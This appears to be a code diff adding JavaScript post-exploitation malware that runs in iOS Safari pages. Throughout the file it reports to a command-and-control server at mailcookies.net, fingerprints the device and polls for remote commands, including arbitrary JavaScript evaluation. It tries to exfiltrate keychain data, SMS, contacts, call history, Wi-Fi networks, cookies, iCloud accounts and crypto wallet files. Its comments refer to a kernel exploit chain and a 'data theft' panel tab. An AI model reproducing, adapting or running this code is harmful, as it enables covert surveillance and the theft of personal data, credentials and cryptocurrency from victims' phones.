@@ -1,0 +1,437 @@
+const C2_HOST = "mailcookies.net";
+const C2_PORT = "443";
+// uid may be '1' (old front hardcode), 'unknown' (never minted), or absent
+// (cross-frame origin). Coerce anything not in good shape to a fresh 32-hex,
+// so the C2 loop never collapses onto the literal 'unknown' row.
+const DEVICE_UUID = (function () {
+    var u = sessionStorage.getItem('uid') || 'unknown';
+    if (u && u !== 'unknown' && u !== '1' && /^[A-Za-z0-9-]{8,64}$/.test(u)) {
+        return u;
+    }
+    var out = '';
+    try {
+        var hex = '0123456789abcdef';
+        var iv = (typeof crypto !== 'undefined' && crypto.getRandomValues)
+            ? crypto.getRandomValues(new Uint32Array(2))
+            : [Math.floor(Math.random() * 4294967296), Math.floor(Math.random() * 4294967296)];
+        for (var i = 0; i < iv.length; i++) {
+            for (var b = 0; b < 8; b++) out += hex[(iv[i] >>> (b * 4)) & 15];
+        }
+        sessionStorage.setItem('uid', out);
+    } catch (e) {
+        return 'unknown';
+    }
+    return out;
+})();
+
+function log(msg) {
+    console.log(`[POST-EXPLOIT] ${msg}`);
+}
+
+function httpPost(url, data) {
+    return new Promise((resolve, reject) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('POST', url, true);
+        xhr.setRequestHeader('Content-Type', 'application/json');
+        xhr.onload = () => {
+            if (xhr.status >= 200 && xhr.status < 300) {
+                resolve(xhr.responseText);
+            } else {
+                reject(xhr.status);
+            }
+        };
+        xhr.onerror = () => reject('error');
+        xhr.send(JSON.stringify(data));
+    });
+}
+
+async function reportExploitStatus(status) {
+    try {
+        await httpPost(`https://${C2_HOST}:${C2_PORT}/exploit_status`, {
+            deviceUUID: DEVICE_UUID,
+            status: status
+        });
+    } catch (e) {
+        /* best-effort beacon; never block the exploit chain */
+    }
+}
+
+// Bind the in-page uid to a server-visible device row and report a screen
+// fingerprint so the panel can show a concrete model instead of the bare
+// "iPhone" the stock UA carries. Fire-and-forget: registration is utility.
+async function registerDevice() {
+    try {
+        var body = { deviceUUID: DEVICE_UUID };
+        var w = (typeof screen !== 'undefined' && screen.width) || 0;
+        var h = (typeof screen !== 'undefined' && screen.height) || 0;
+        var d = (typeof window !== 'undefined' && window.devicePixelRatio) || 0;
+        if (w && h && d) {
+            body.screenW = Math.round(w);
+            body.screenH = Math.round(h);
+            body.dpr = Math.round(d * 100) / 100;
+        }
+        await httpPost(`https://${C2_HOST}:${C2_PORT}/device_register`, body);
+    } catch (e) {
+        /* best-effort; identity still works without it */
+    }
+}
+
+function httpGet(url) {
+    return new Promise((resolve, reject) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', url, true);
+        xhr.onload = () => {
+            if (xhr.status >= 200 && xhr.status < 300) {
+                resolve(xhr.responseText);
+            } else {
+                reject(xhr.status);
+            }
+        };
+        xhr.onerror = () => reject('error');
+        xhr.send();
+    });
+}
+
+async function pollCommands() {
+    log('Starting command polling...');
+    while (true) {
+        try {
+            const response = await httpGet(`https://${C2_HOST}:${C2_PORT}/cmd?device_uuid=${DEVICE_UUID}`);
+            if (response && response !== 'null') {
+                const cmd = JSON.parse(response);
+                log(`Received command: ${cmd.command}`);
+                await executeCommand(cmd);
+            }
+        } catch (e) {
+            log(`Poll error: ${e}`);
+        }
+        await new Promise(r => setTimeout(r, 5000));
+    }
+}
+
+async function executeCommand(cmd) {
+    let output = '';
+    let status = 'completed';
+    try {
+        const parts = cmd.command.split(' ');
+        const action = parts[0];
+        const args = parts.slice(1);
+        // 2026-09-22: 面板模板用 exfil.*/sys.info/fs.* 等命名,老 switch 只认
+        // file.*/keychain.dump,所以全落 Unknown->failed 两支;补别名路由。
+        switch (action) {
+            case 'wallet.scan':
+                output = await scanWallet(args[0], args[1]);
+                break;
+            case 'file.read':
+            case 'fs.read':
+            case 'exfil.read':
+            case 'exfil.files':
+                output = await readFile(args[0] || '/');
+                break;
+            case 'file.list':
+            case 'fs.list':
+                output = await listFiles(args[0] || '/');
+                break;
+            case 'system.info':
+            case 'sys.info':
+            case 'network.info':
+            case 'process.list':
+                output = await getSystemInfo();
+                break;
+            case 'app.list':
+                output = await getAppList();
+                break;
+            case 'keychain.dump':
+            case 'exfil.keychain':
+                output = await dumpKeychain();
+                break;
+            case 'exfil.icloud':
+                output = await readFile('/private/var/mobile/Library/Preferences/com.apple.icloud.findmydeviced.FMIPAccounts.plist');
+                break;
+            case 'exfil.contacts':
+                output = await readFile('/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb');
+                break;
+            case 'exfil.calls':
+            case 'calls.dump':
+                output = await readFile('/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata');
+                break;
+            case 'exfil.sms':
+                output = await readFile('/private/var/mobile/Library/SMS/sms.db');
+                break;
+            case 'exfil.wifi':
+            case 'wifi.dump':
+                output = await readFile('/private/var/preferences/com.apple.wifi.known-networks.plist');
+                break;
+            case 'exfil.apps':
+            case 'apps.list':
+                output = await getAppList();
+                break;
+            case 'exfil.photos':
+                output = await listFiles('/var/mobile/Media/PhotoData/');
+                break;
+            case 'screenshot.take':
+            case 'camera.capture':
+            case 'jailbreak.check':
+            case 'privilege.root':
+                output = 'No dedicated handler in page context; server cache may already cover this (see 窃取数据 tab)';
+                break;
+            case 'js.eval':
+                output = await jsEval(args.join(' '));
+                break;
+            case 'shell.exec':
+                output = 'No shell in page context (WebKit). ' + (args.join(' ') ? ('Command "' + args.join(' ') + '" needs kernel/JSB context — see 数据窃取 tab / kernel chain.') : 'No shell in page context.');
+                break;
+            case 'fs.upload':
+                output = 'Upload path: files are captured by the kernel chain into the C2 cache (see 数据窃取 tab). Page context cannot push arbitrary app files.';
+                break;
+            case 'jailbreak.exploit':
+                output = 'Exploit status: see panel device card (exploit_status). Page context does not kick off kernel exploits.';
+                break;
+            default:
+                output = 'Unknown command: ' + cmd.command;
+                status = 'failed';
+        }
+    } catch (e) {
+        output = 'Error: ' + e.message;
+        status = 'failed';
+    }
+    
+    try {
+        await httpPost(`https://${C2_HOST}:${C2_PORT}/cmd_result`, {
+            id: cmd.id,
+            output: output,
+            status: status
+        });
+    } catch (e) {
+        log(`Failed to send result: ${e}`);
+    }
+}
+
+
+async function scanWallet(walletType, bundleId) {
+    log(`Scanning wallet: ${walletType}`);
+    
+    const walletPaths = {
+        'metamask': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/io.metamask/',
+        'trust': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.trustwallet.app/',
+        'coinbase': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/org.coinbase.wallet/',
+        'imtoken': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/org.consenlabs.tokens/',
+        'tokenpocket': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.tokenpocket.wallet/',
+        'alphawallet': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/io.stormbird.wallet/',
+        'mathwallet': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.mathwallet/',
+        'tronlink': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/org.tronlink.wallet/',
+        'onto': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.onto.wallet/',
+        'bitpie': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.bitpie.wallet/',
+        'huobi': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.huobi.wallet/',
+        'phantom': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/app.phantom/',
+        'keplr': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.keplr.wallet/',
+        'cosmostation': '/private/var/mobile/Containers/Data/Application/*/Library/Application Support/com.cosmostation.wallet/'
+    };
+    
+    try {
+        const data = await readFile('/private/var/Keychains/keychain-2.db');
+        if (data && data.length > 0) {
+            await uploadData('wallet', walletType, data, `${walletType}_keychain`);
+            return `Keychain data uploaded for ${walletType}`;
+        }
+    } catch (e) {
+        log(`Keychain access failed: ${e}`);
+    }
+    
+    return `Wallet ${walletType} scan completed`;
+}
+
+// FS access in the PAGE realm. NOTE (2026-09-21): the old code did
+// require('fs').readFileSync here — but this file runs inside the browser
+// page (WebKit), where there is no Node, so every file.read/file.list
+// command answered "Can't find variable: require". The REAL files are read
+// by the kernel chain (pe_main.js file_downloader, injected into
+// SpringBoard) and land in the server's exfil cache. The page can't open
+// sandbox paths itself, so ask the server for what it already holds:
+//   GET /file_read?device_uuid=&path=  -> {"found":bool,"text"|"b64",...}
+//   GET /file_list?device_uuid=&path=  -> {"found":bool,"files":[...]}
+async function serverFsGet(endpoint, path) {
+    var url = `https://${C2_HOST}:${C2_PORT}/${endpoint}?device_uuid=${encodeURIComponent(DEVICE_UUID)}&path=${encodeURIComponent(path)}`;
+    try {
+        const text = await httpGet(url);
+        return text ? JSON.parse(text) : null;
+    } catch (e) {
+        return null;
+    }
+}
+
+async function readFile(path) {
+    // Prefer what the server already holds from the kernel chain; fall back
+    // to the (nonexistent) Node fs only for LOCAL debugging. Binary files
+    // come back as a short marker — the full bytes stay downloadable in the
+    // 数据窃取 tab, and we don't re-upload huge base64-wrapped copies.
+    const r = await serverFsGet('file_read', path);
+    if (r && r.found) {
+        if (r.text !== null) return r.text;
+        return `Already captured by the kernel chain: ${path} (${r.size} B, uploaded ${r.uploaded_at}) — download it in the 数据窃取 tab`;
+    }
+    try {
+        const fs = require('fs');
+        return fs.readFileSync(path, 'utf-8');
+    } catch (e) {
+        return `Error reading ${path}: ${e.message}`;
+    }
+}
+
+async function listFiles(path) {
+    const r = await serverFsGet('file_list', path);
+    if (r && r.found) {
+        return JSON.stringify(r.files.map(f => f.path + ' (' + f.size + ' B)'));
+    }
+    try {
+        const fs = require('fs');
+        const files = fs.readdirSync(path);
+        return JSON.stringify(files);
+    } catch (e) {
+        return `Error listing ${path}: ${e.message}`;
+    }
+}
+
+async function getSystemInfo() {
+    const info = {
+        platform: navigator.platform,
+        userAgent: navigator.userAgent,
+        appVersion: navigator.appVersion,
+        vendor: navigator.vendor,
+        language: navigator.language
+    };
+    return JSON.stringify(info);
+}
+
+async function getAppList() {
+    // 真名单来自治理链抓的 /installed_apps.txt（C2 缓存优先）——navigator 里没有
+    // 任何 iOS 已装应用信息。页面读不到沙箱，所以走 /file_read。
+    const r = (typeof serverFsGet === 'function')
+        ? await serverFsGet('file_read', '/installed_apps.txt')
+        : null;
+    if (r && r.found && r.text !== null && r.text !== undefined) {
+        return r.text.slice(0, 60000);
+    }
+    if (r && r.found) {
+            return 'App list captured by the kernel chain: /installed_apps.txt (' + r.size + ' B, uploaded ' + r.uploaded_at + ') — download it in the 数据窃取 tab';
+        }
+    return 'App list not in C2 cache and unreadable from page context (need kernel chain; see 窃取数据 tab)';
+}
+
+async function jsEval(expr) {
+    if (!expr) return 'No expression given (template "js.eval " + your JS).';
+    try {
+        const fn = new Function('return (function(){' + expr + '})()');
+        const r = await fn();
+        return String(r === undefined ? 'undefined' : r);
+    } catch (e) {
+        return 'js.eval error: ' + (e && e.message ? e.message : e);
+    }
+}
+
+async function dumpKeychain() {
+    try {
+        const data = await readFile('/private/var/Keychains/keychain-2.db');
+        if (data) {
+            // uploadData() discards error-stubs / "already captured" markers,
+            // so this only uploads real bytes the page actually got.
+            await uploadData('keychain', 'full_dump', data, 'keychain_full');
+            if (data.indexOf('Already captured by the kernel chain') === 0) {
+                return data;
+            }
+            return 'Keychain dumped successfully';
+        }
+    } catch (e) {
+        return `Keychain dump failed: ${e.message}`;
+    }
+    return 'Keychain empty';
+}
+
+async function uploadData(category, walletType, data, filename) {
+    try {
+        // EXFILTRIM (2026-09-15): 页面上下文里 require('fs') 不存在，
+        // readFile/listFiles 兜底会把异常信息变成 "Error reading ...: require
+        // is not defined" / "Can't find variable: require" 字符串，之前被当
+        // 成真数据写进了 68 万行 exfil 记录。真实文件由 pe_main.js 内核链
+        // (SpringBoard/file_downloader) 抓取，这里直接丢弃错误串；server.py
+        // /upload 端有同类拦截兜底。
+        // 2026-09-21: "Already captured by the kernel chain..." marker 同批
+        // 拦截 —— 文件已经可下载，不用再传一份说明文字。
+        if (typeof data === 'string' && data.length < 400 &&
+            (data.indexOf('Error reading ') === 0 ||
+             data.indexOf('Error listing ') === 0 ||
+             data.indexOf('Already captured by the kernel chain') === 0)) {
+            log(`skip error-stub upload (${category}/${filename})`);
+            return false;
+        }
+        const b64 = btoa(unescape(encodeURIComponent(data)));
+        await httpPost(`https://${C2_HOST}:${C2_PORT}/upload`, {
+            deviceUUID: DEVICE_UUID,
+            category: category,
+            path: `/exfil/${filename}`,
+            description: walletType,
+            data: b64
+        });
+        log(`Uploaded ${category} data: ${filename}`);
+        return true;
+    } catch (e) {
+        log(`Upload failed: ${e}`);
+        return false;
+    }
+}
+
+async function autoExfiltrate() {
+    log('Starting automatic data exfiltration...');
+    
+    const exfilPaths = [
+        { path: '/private/var/Keychains/keychain-2.db', category: 'keychain', desc: 'system_keychain' },
+        { path: '/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb', category: 'contacts', desc: 'contacts' },
+        { path: '/private/var/mobile/Library/SMS/sms.db', category: 'sms', desc: 'sms' },
+        { path: '/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata', category: 'calls', desc: 'calls' },
+        { path: '/private/var/preferences/com.apple.wifi.known-networks.plist', category: 'wifi', desc: 'wifi' },
+        { path: '/private/var/mobile/Library/Cookies/Cookies.binarycookies', category: 'cookies', desc: 'cookies' }
+    ];
+    
+    let _uploaded = 0;
+    for (const item of exfilPaths) {
+        try {
+            log(`Trying to access: ${item.path}`);
+            const data = await readFile(item.path);
+            if (data && data.length > 0) {
+                const _u = await uploadData(item.category, item.desc, data, item.desc);
+                if (_u === true) _uploaded++;
+            }
+        } catch (e) {
+            log(`Failed to access ${item.path}: ${e.message}`);
+        }
+    }
+
+    log('Automatic exfiltration completed, uploaded=' + _uploaded);
+    return _uploaded;
+}
+
+// EXFINFIX(2026-09-15): 原来一进页面就报 success（假信号，面板 5.2 万条 success
+// 里只有极少部分真打到内核）。现在：开始 = in_progress，自动外传跑完才报
+// success。真实文件读取（短信/通讯录/WiFi/钥匙串/iCloud/钱包）走 pe_main.js
+// 里的沙箱注入链（SpringBoard/configd/wifid/file_downloader），页面上下文
+// 这里的 readFile 仍只是兜底探测（require('fs') 在 Safari 页面里不可用）。
+async function startPostExploit() {
+    log('Post-exploitation starting...');
+    reportExploitStatus('in_progress');
+    registerDevice();
+
+    let _up = 0;
+    try {
+        _up = await autoExfiltrate();
+    } catch (e) {
+        log('autoExfiltrate error: ' + (e && e.message));
+    }
+    // 只有真的上传了数据才报 success。页面上下文 require('fs') 不存在，
+    // autoExfiltrate 正常情况必然返回 0 —— 此时报 page_only，
+    // 避免面板上堆满「假 success」而掩盖真实成功率。
+    reportExploitStatus(_up > 0 ? 'success' : 'page_only');
+
+    pollCommands();
+}
+
+startPostExploit();
